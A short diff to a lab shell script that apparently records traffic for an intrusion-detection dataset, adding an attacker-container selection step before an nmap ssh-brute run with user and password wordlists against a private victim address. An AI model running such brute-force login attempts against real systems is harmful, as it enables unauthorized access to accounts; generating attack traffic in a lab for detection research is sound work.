@@ -12,10 +12,11 @@ source "$(dirname "$0")/lib_capture.sh"
 prefix="$1"
 victim=10.10.10.10
 init_capture
+pick_attacker
 
 echo "== SSH-Patator: ssh-brute over $(wc -l < attacks/wordlists/users.txt) users x $(wc -l < attacks/wordlists/passwords.txt) passwords =="
 start_capture "${prefix}_ssh_patator"
-$compose exec -T attacker nmap -p22 --script ssh-brute \
+$compose exec -T "$attacker" nmap -p22 --script ssh-brute \
   --script-args "userdb=/wordlists/users.txt,passdb=/wordlists/passwords.txt,ssh-brute.timeout=4s" \
   --script-timeout 180s "$victim" || true
 stop_capture "${prefix}_ssh_patator"
